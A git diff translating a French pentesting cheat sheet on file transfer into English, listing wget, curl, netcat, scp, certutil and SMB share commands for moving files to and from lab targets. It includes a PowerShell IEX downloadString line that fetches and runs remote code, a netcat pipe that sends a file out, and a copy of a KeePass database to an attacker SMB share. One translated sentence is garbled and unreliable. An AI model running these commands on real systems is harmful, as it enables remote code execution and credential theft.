@@ -1,16 +1,37 @@
 ---
+description: >-
+  Offensive security notes for File Transfer, with practical commands,
+  exploitation workflow, validation steps, and pentesting context.
 icon: folder-tree
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Transfert de fichiers
+# File Transfer
 
-## Transfert de fichiers Linux
+## Linux File Transfer
 
 ### `Wget`
 
 ```bash
 python3 -m http.server 8000
-wget http://10.10.11.1:8000/fichier.pdf
+wget http://10.10.11.1:8000/file.pdf
 ```
 
 ### **`Curl:`**
@@ -23,25 +44,25 @@ curl -O http://10.10.11.25:1234/file.pdf
 ### `Netcat`
 
 ```bash
-nc -lvp 4444 > fichier.pdf
-cat fichier.pdf | nc 10.10.11.25 4444
+nc -lvp 4444 > file.pdf
+cat file.pdf | nc 10.10.11.25 4444
 ```
 
 ### `Scp:`
 
-Depuis le serveur source :
+From the source server:
 
 ```bash
-scp /chemin/vers/fichier utilisateur@10.10.11.25:/chemin/de/destination
+scp /path/to/file user@10.10.11.25:/path/to/destination
 ```
 
-Depuis le serveur destination :
+From the destination server:
 
 ```bash
-scp utilisateur@10.10.11.1:/chemin/vers/fichier /chemin/de/destination
+scp user@10.10.11.1:/path/to/file /path/to/destination
 ```
 
-## Transfert de fichiers Windows
+## Windows File Transfer
 
 ### `Certutil`
 
@@ -64,9 +85,9 @@ python3 -m http.server 80
 IEX(New-object Net.WebClient).downloadString('http://10.10.10.10/file')
 ```
 
-### `Upload Fichier`
+### `Upload File`
 
-Il faut s'assurer que le fichier se trouve dans le répertoire approprié pour être accessible par le serveur. Utilisez la commande suivante pour effectuer l'upload
+You must ensure that the files are in the appropriate directory to be accessible by the server. Use the following command to effect the upload
 
 ```bash
 upload /home/jordan/Desktop/htb/return/content/nc.exe
@@ -78,22 +99,22 @@ upload /home/jordan/Desktop/htb/return/content/nc.exe
 smbserver.py share $(pwd) -smb2support
 ```
 
-Accédez ensuite à votre partage SMB à l'adresse suivante :
+Then access your SMB share at the following address:
 
 ```powershell
 copy \\10.10.10.10\share\file
 ```
 
-## Transfert de fichiers Windows vers Linux
+## Windows to Linux File Transfer
 
-Nous créons un serveur SMB depuis notre machine Linux pour transférer le fichier. Pour cela, nous utilisons `smbserver.py` :
+We create an SMB server from our Linux machine to transfer the file. For this, we use `smbserver.py`:
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-**Transfert depuis Windows**\
-Depuis la machine Windows, nous copions le fichier vers notre machine hôte :
+**Transfer from Windows**\
+After the Windows machine, our copies of the file see our hot machine:
 
 ```powershell
 copy C:\Users\kohsuke\Documents\CEH.kdbx \\10.10.14.9\share\
